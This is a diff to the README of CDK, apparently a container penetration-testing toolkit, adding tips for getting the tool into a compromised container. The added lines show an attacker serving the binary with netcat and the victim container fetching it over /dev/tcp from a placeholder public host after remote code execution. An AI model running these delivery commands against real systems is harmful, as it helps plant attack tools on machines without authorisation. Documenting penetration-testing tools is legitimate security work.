@@ -18,9 +18,27 @@ Currently still under development, submit [issues](https://github.com/cdk-team/C
 
 ## Installation
 
-Download latest release in: https://github.com/cdk-team/CDK/releases/
+Download latest release in https://github.com/cdk-team/CDK/releases/
 
-Drop executable files into target container and start testing.
+Drop executable files into the target container and start testing.
+
+### TIPS: Deliver CDK into target container in real-world penetration testing
+
+If you have an exploit that can upload a file, then you can upload CDK binary directly.
+
+If you have an RCE exploit, but the target container has no `curl` or `wget`, you can use the following method to deliver CDK:
+
+1. First, host CDK binary on your host with public IP.
+```
+(on your host)
+nc -lvp 999 < cdk
+```
+
+2. Inside the victim container execute 
+```
+cat < /dev/tcp/(your_public_host_ip)/(port) > cdk
+chmod a+x cdk
+```
 
 ## Usage
 ```
